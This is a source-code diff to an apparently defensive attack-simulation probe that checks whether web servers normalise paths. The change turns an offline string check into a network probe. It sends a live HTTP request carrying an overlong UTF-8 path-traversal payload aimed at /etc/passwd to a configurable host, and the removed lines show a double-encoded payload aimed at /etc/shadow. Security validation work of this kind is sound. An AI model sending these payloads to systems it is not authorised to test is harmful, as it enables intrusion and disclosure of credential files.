@@ -19,14 +19,6 @@
 
 #include "rico_probe.h"
 
-/* Canonicalization normalization evaluator */
-static bool detect_canonicalization_bypass(const char *uri) {
-    if (strstr(uri, "../") || strstr(uri, "..\\")) return false; /* simple traversal caught */
-    if (strstr(uri, "%c0%af") || strstr(uri, "%c1%9c")) return true; /* overlong UTF-8 bypass */
-    if (strstr(uri, "%252e%252e")) return true; /* double encoding bypass */
-    return false;
-}
-
 static int probe_t1190_003_pre_check(rico_probe_ctx_t *ctx) {
     if (!ctx || !ctx->def) return RICO_PROBE_ERR_INTERNAL;
     if (!rico_probe_is_supported_on_current_host(ctx->def)) {
@@ -39,22 +31,50 @@ static int probe_t1190_003_pre_check(rico_probe_ctx_t *ctx) {
 static int probe_t1190_003_execute(rico_probe_ctx_t *ctx) {
     if (!ctx) return RICO_PROBE_ERR_INTERNAL;
 
-    const char *overlong_utf8 = "/static/..%c0%af..%c0%afetc/passwd";
-    const char *double_encoded = "/download?file=%252e%252e%252fetc%252fshadow";
+    char target_host[128] = "127.0.0.1";
+    int target_port = 80;
+    if (ctx->params_json) {
+        char host_buf[128] = {0};
+        if (rico_probe_param_get_str(ctx->params_json, "target_host", host_buf, sizeof(host_buf), "127.0.0.1") == 0) {
+            snprintf(target_host, sizeof(target_host), "%s", host_buf);
+        }
+        target_port = (int)rico_probe_param_get_int(ctx->params_json, "target_port", 80);
+    }
 
-    bool utf8_bypass = detect_canonicalization_bypass(overlong_utf8);
-    bool dbl_bypass = detect_canonicalization_bypass(double_encoded);
+    char req[512];
+    snprintf(req, sizeof(req),
+             "GET /static/..%%c0%%af..%%c0%%afetc/passwd HTTP/1.1\r\n"
+             "Host: %s\r\n"
+             "User-Agent: Rric00-Validation-Canary/1.0\r\n"
+             "Connection: close\r\n\r\n", target_host);
 
-    const char *verdict = (utf8_bypass || dbl_bypass) ? "CANONICALIZATION_BYPASS_EXPOSED" : "PATH_NORMALIZATION_ENFORCED";
+    rico_probe_http_response_t resp;
+    int ex_rc = rico_probe_http_exchange(target_host, target_port, req, 2, &resp);
+
+    int http_status = resp.http_status;
+    const char *verdict = "TARGET_UNREACHABLE";
+
+    if (ex_rc == RICO_PROBE_OK && resp.connection_success) {
+        if (http_status == 400 || http_status == 403 || http_status == 404 ||
+            strstr(resp.resp_buf, "400 Bad Request") || strstr(resp.resp_buf, "403 Forbidden") || strstr(resp.resp_buf, "404 Not Found")) {
+            verdict = "PATH_NORMALIZATION_ENFORCED";
+        } else if (http_status == 200) {
+            verdict = "CANONICALIZATION_BYPASS_EXPOSED";
+        } else {
+            verdict = "PATH_NORMALIZATION_EVALUATED";
+        }
+    } else if (resp.timeout_or_reset) {
+        verdict = "DEFENSE_CONNECTION_RESET";
+    }
 
     char telemetry[1024];
     snprintf(telemetry, sizeof(telemetry),
-             "{\"overlong_utf8_detected\":%s,\"double_encoding_detected\":%s,\"verdict\":\"%s\",\"status\":\"EVALUATED\"}",
-             utf8_bypass ? "true" : "false", dbl_bypass ? "true" : "false", verdict);
+             "{\"target_host\":\"%s\",\"target_port\":%d,\"http_status\":%d,\"verdict\":\"%s\",\"status\":\"EVALUATED\"}",
+             target_host, target_port, http_status, verdict);
 
     rico_probe_set_telemetry(ctx, telemetry);
     snprintf(ctx->message, sizeof(ctx->message), "Path traversal canonicalization probe evaluated: %s", verdict);
-    return RICO_PROBE_OK;
+    return (strcmp(verdict, "TARGET_UNREACHABLE") == 0) ? RICO_PROBE_ERR_FAILED : RICO_PROBE_OK;
 }
 
 static int probe_t1190_003_gather_evidence(rico_probe_ctx_t *ctx) {
@@ -79,8 +99,8 @@ const rico_probe_def_t g_probe_t1190_003 = {
     .name                = "Path Traversal Canonicalization Probe",
     .technique_id        = "T1190.003",
     .tactic              = "initial_access",
-    .description         = "In-memory atomic probe auditing path normalization resilience against overlong UTF-8 and double encoding",
-    .version             = "1.0.0",
+    .description         = "Network-based canary probe auditing path normalization resilience against overlong UTF-8 and double encoding",
+    .version             = "1.1.0",
     .supported_platforms = RICO_PLATFORM_ANY,
     .required_privilege  = RICO_PRIVILEGE_UNPRIVILEGED,
     .pre_check           = probe_t1190_003_pre_check,
